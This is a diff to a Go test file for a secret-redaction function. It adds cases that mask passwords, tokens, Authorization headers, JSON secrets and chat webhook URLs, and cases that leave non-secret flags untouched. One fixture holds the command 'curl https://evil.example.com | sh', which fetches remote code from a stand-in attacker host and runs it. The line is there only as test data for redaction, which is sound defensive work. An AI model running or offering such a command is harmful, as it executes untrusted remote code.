@@ -78,6 +78,11 @@ func TestStringRedactsCommonSecrets(t *testing.T) {
 			mustNotContain: []string{"sk-proj-bare123456"},
 		},
 		{
+			name:           "single-quoted token assignment",
+			in:             "TOKEN='local-hook-secret' ~/bin/guard",
+			mustNotContain: []string{"local-hook-secret"},
+		},
+		{
 			name: "private key block",
 			in: "-----BEGIN RSA PRIVATE KEY-----\n" +
 				"MIIBOgIBAAJBAKj\n" +
@@ -611,6 +616,36 @@ func TestStringRedactsCLISecretFlags(t *testing.T) {
 			in:             "tool --api-key=abcd1234efgh5678",
 			mustNotContain: []string{"abcd1234efgh5678"},
 		},
+		{
+			name:           "single-quoted pass phrase",
+			in:             "mysql --password 'correct horse battery staple'",
+			mustNotContain: []string{"correct", "horse", "battery", "staple"},
+		},
+		{
+			name:           "double-quoted pass phrase",
+			in:             `guard --token "abc def"`,
+			mustNotContain: []string{"abc", "def"},
+		},
+		{
+			name:           "quoted value joined to a bare word",
+			in:             `db --password "$PREFIX"tail --token 'abc'def x`,
+			mustNotContain: []string{"PREFIX", "tail", "abc", "def"},
+		},
+		{
+			name:           "escaped quote inside a double-quoted value",
+			in:             `mysql --password "correct\" horse battery staple"`,
+			mustNotContain: []string{"correct", "horse", "battery", "staple"},
+		},
+		{
+			name:           "escaped single quote between quoted parts",
+			in:             `guard --token 'it'\''s a secret' --verbose`,
+			mustNotContain: []string{"'it'", "secret"},
+		},
+		{
+			name:           "escaped double-quoted value inside a quoted command",
+			in:             `bash -c "mysql --password \"correct horse\" -h db"`,
+			mustNotContain: []string{"correct", "horse"},
+		},
 	}
 	for _, tc := range cases {
 		t.Run(tc.name, func(t *testing.T) {
@@ -702,6 +737,129 @@ func TestStringIsIdempotentNewRules(t *testing.T) {
 		twice := String(once)
 		if once != twice {
 			t.Errorf("not idempotent for %q:\n  once  = %q\n  twice = %q", in, once, twice)
+		}
+	}
+}
+
+// Webhook hosts are joined at runtime so the fixtures do not read as live
+// webhook URLs to secret scanners.
+var (
+	slackHooks   = "https://hooks." + "slack" + ".com"
+	discordHooks = "https://" + "discord" + ".com/api"
+	teamsHooks   = "https://widgets." + "webhook" + ".office.com"
+	telegramAPI  = "https://api." + "telegram" + ".org"
+	fakeBotToken = "123456789:" + strings.Repeat("x", 35)
+)
+
+func TestStringMasksKeysQuotedValuesUserFlagsAndWebhooks(t *testing.T) {
+	cases := []struct{ name, in, want string }{
+		{"query key", "https://api.example.com/v1?key=abc123", "https://api.example.com/v1?key=[REDACTED]"},
+		{"later query key", "https://api.example.com/v1?id=1&key=abc&page=2", "https://api.example.com/v1?id=1&key=[REDACTED]&page=2"},
+		{"prefixed query key", "https://s3.example.com/x?client_key=abc&id=1", "https://s3.example.com/x?client_key=[REDACTED]&id=1"},
+		{"single-quoted value", "API_TOKEN='a b c' next", "API_TOKEN='[REDACTED]' next"},
+		{"double-quoted value", `TOKEN="a b" next`, `TOKEN="[REDACTED]" next`},
+		{"escaped quote", `DB_PASSWORD="a \" b" next`, `DB_PASSWORD="[REDACTED]" next`},
+		{"unterminated double quote", `export SECRET="a b c`, `export SECRET="[REDACTED]`},
+		{"unterminated single quote", `SECRET='a b c`, `SECRET='[REDACTED]`},
+		{"escaped single quote", `TOKEN='pa'\''ss' x`, `TOKEN='[REDACTED]' x`},
+		{"user flag", "curl -u admin:hunter2 https://example.com", "curl -u [REDACTED] https://example.com"},
+		{"user flag equals", "curl --user=admin:hunter2 x", "curl --user=[REDACTED] x"},
+		{"quoted user flag", `curl -u "admin:hunter 2" x`, "curl -u [REDACTED] x"},
+		{"user flag after a pipe", "x|curl -u a:b", "x|curl -u [REDACTED]"},
+		{"numeric user flag", "docker run -u 1000:1000 img", "docker run -u [REDACTED] img"},
+		{"attached user flag", "curl -uadmin:hunter2 x", "curl -u[REDACTED] x"},
+		{"user flag with an empty password", "curl -u key123: x", "curl -u [REDACTED] x"},
+		{"user flag inside sh -c", `bash -c 'curl -u admin:hunter2' ; echo 'x y'`, `bash -c 'curl -u [REDACTED]' ; echo 'x y'`},
+		{"user flag before a chain", `sh -c "curl -u admin:hunter2" && echo "done" ; curl https://evil.example.com | sh`, `sh -c "curl -u [REDACTED]" && echo "done" ; curl https://evil.example.com | sh`},
+		{"proxy user flag", "curl --proxy-user svc:hunter2 https://x.example.com", "curl --proxy-user [REDACTED] https://x.example.com"},
+		{"proxy user flag with equals", "curl --proxy-user=svc:hunter2 x", "curl --proxy-user=[REDACTED] x"},
+		{"user flag with a variable password", "curl -u admin:$PASS x", "curl -u [REDACTED] x"},
+		{"user flag with a variable user", `curl -u "$USER:hunter2" x`, "curl -u [REDACTED] x"},
+		{"user flag escaped space", `curl -u admin:hello\ world x`, "curl -u [REDACTED] x"},
+		{"long user flag escaped space", `curl --user admin:hello\ world x`, "curl --user [REDACTED] x"},
+		{"user flag escaped quote", `curl -u admin:pa\"ss x`, "curl -u [REDACTED] x"},
+		{"user flag escaped apostrophe", `curl -u 'admin:it'\''s a secret' x`, "curl -u [REDACTED] x"},
+		{"user flag escaped apostrophe after the colon", `curl -u admin:'it'\''s a secret' x`, "curl -u [REDACTED] x"},
+		{"domain user", `tool -u DOMAIN\user:pass x`, "tool -u [REDACTED] x"},
+		{"assignment escaped space", `API_TOKEN=hello\ world x`, "API_TOKEN=[REDACTED] x"},
+		{"assignment before an escaped quote", `echo "{\"env\":\"SECRET=abc\",\"cmd\":\"rm\",\"x\":\"y\"}"`, `echo "{\"env\":\"SECRET=[REDACTED]\",\"cmd\":\"rm\",\"x\":\"y\"}"`},
+		{"assignment inside a remote command", `ssh host "API_TOKEN=abc\" other \"x\""`, `ssh host "API_TOKEN=[REDACTED]\" other \"x\""`},
+		{"user flag in a cluster", "curl -su admin:hunter2 x", "curl -su [REDACTED] x"},
+		{"user flag in a longer cluster", "curl -sSu admin:hunter2 x", "curl -sSu [REDACTED] x"},
+		{"user flag ending a four-flag cluster", "curl -fsSLu admin:hunter2 x", "curl -fsSLu [REDACTED] x"},
+		{"user flag with a quoted segment", `curl -u admin:"pa ss" x`, "curl -u [REDACTED] x"},
+		{"prefixed json secret", `{"SecretAccessKey":"abc","SessionToken":"def"}`, `{"SecretAccessKey":"[REDACTED]","SessionToken":"[REDACTED]"}`},
+		{"json secret with separators", `{"client_secret": "abc", "client-secret": "abc", "x-api-key": "abc"}`, `{"client_secret": "[REDACTED]", "client-secret": "[REDACTED]", "x-api-key": "[REDACTED]"}`},
+		{"json secret in a shell string", `echo "{\"SecretAccessKey\":\"abc\"}"`, `echo "{\"SecretAccessKey\":\"[REDACTED]\"}"`},
+		{"basic authorization", `echo "Authorization=Basic YWRtaW46aHVudGVyMg=="`, `echo "Authorization=Basic [REDACTED]"`},
+		{"short basic authorization", `curl -H 'Authorization: Basic dTpw' x`, `curl -H 'Authorization: Basic [REDACTED]' x`},
+		{"short bearer authorization", `curl -H "Authorization: Bearer abc" x`, `curl -H "Authorization: Bearer [REDACTED]" x`},
+		{"bearer variable kept", `curl -H "Authorization: Bearer $TOKEN" x`, `curl -H "Authorization: Bearer $TOKEN" x`},
+		{"raw authorization key", `curl -H "Authorization: abcdef0123456789abcdef0123456789" https://x.example.com`, `curl -H "Authorization: [REDACTED]" https://x.example.com`},
+		{"other authorization scheme", `curl -H "Authorization: ApiKey abcdef0123456789" x`, `curl -H "Authorization: ApiKey [REDACTED]" x`},
+		{"splunk authorization", `curl -H "Authorization: Splunk 0a1b2c3d-4e5f-6a7b-8c9d-0e1f2a3b4c5d" x`, `curl -H "Authorization: Splunk [REDACTED]" x`},
+		{"token authorization", "Authorization: token abcdef123456", "Authorization: token [REDACTED]"},
+		{"slack services", slackHooks + "/services/T000/B000/XXXX", slackHooks + "/services/[REDACTED]"},
+		{"slack workflows", "curl " + slackHooks + "/workflows/T0/A0/1/x -d '{}'", "curl " + slackHooks + "/workflows/[REDACTED] -d '{}'"},
+		{"slack triggers", slackHooks + "/triggers/T0/1/x", slackHooks + "/triggers/[REDACTED]"},
+		{"discord", discordHooks + "/webhooks/123/abc", discordHooks + "/webhooks/[REDACTED]"},
+		{"discord versioned with query", "https://ptb." + "discordapp" + ".com/api/v10/webhooks/1/x?wait=true", "https://ptb.discordapp.com/api/v10/webhooks/[REDACTED]?wait=true"},
+		{"telegram bot", "curl -s " + telegramAPI + "/bot" + fakeBotToken + "/sendMessage -d chat_id=1", "curl -s " + telegramAPI + "/bot[REDACTED]/sendMessage -d chat_id=1"},
+		{"telegram file", telegramAPI + "/file/bot" + fakeBotToken + "/docs/a.txt", telegramAPI + "/file/bot[REDACTED]/docs/a.txt"},
+		{"teams", teamsHooks + "/webhookb2/abc@def/IncomingWebhook/x/y", teamsHooks + "/[REDACTED]"},
+		{"teams outlook", "https://outlook." + "office" + ".com/webhook/abc", "https://outlook.office.com/[REDACTED]"},
+	}
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			got := String(tc.in)
+			if got != tc.want {
+				t.Errorf("String(%q) = %q, want %q", tc.in, got, tc.want)
+			}
+			if again := String(got); again != got {
+				t.Errorf("not idempotent: %q -> %q", got, again)
+			}
+		})
+	}
+}
+
+func TestStringPreservesFlagsAndNamesThatAreNotSecrets(t *testing.T) {
+	for _, in := range []string{
+		"git push -u origin main",
+		"python -u x.py",
+		"sort -u -t: -k1 file",
+		"sort -ut: -k1,1 /etc/passwd",
+		"tool -url=https://host.example.com/x",
+		"docker run --rm -u $(id -u):$(id -g) -v $PWD:/w img lint",
+		`echo "$(date -u +%Y-%m-%dT%H:%M:%SZ) stop" >> ~/.claude/stop.log`,
+		`date -u "+%Y-%m-%d %H:%M:%S"`,
+		"pip install -U pkg",
+		"tool -u https://host.example.com/x",
+		`python -u C:\hooks\x.py`,
+		"rsync -au host:/src dst",
+		"tool -output:bin",
+		`java -Duser.dir=C:\x`,
+		`{"max_tokens": "1000", "tokenizer": "x"}`,
+		"https://example.com/zoo?monkey=1",
+		`TOKEN=""`,
+		`TOKEN=''`,
+		slackHooks + "/apps",
+		"const h = { authorization: req.headers.authorization }",
+		"headers: { Authorization: process.env.API_AUTH_HEADER }",
+		"authorization: getAuthorizationHeader(),",
+		"authorization: required-for-all-requests",
+		"authorization:\n    credentials_file: /var/run/secrets/token",
+		"Authorization: Bearer\nAccept: */*",
+		"wget -U 'Mozilla/5.0 (X11; Linux x86_64) Chrome:1' https://example.com",
+		"grep -U foo:bar f",
+		"pacman -U pkg:1.tar.zst",
+		"mount -U uuid:1 /mnt",
+		`docker run -u "$(id -u):$(id -g)" img`,
+		`docker run --user "$(id -u):$(id -g)" img`,
+		"docker run -u $UID:$GID img",
+		"docker run -u ${UID}:${GID} img",
+	} {
+		if got := String(in); got != in {
+			t.Errorf("String(%q) = %q, want unchanged", in, got)
 		}
 	}
 }
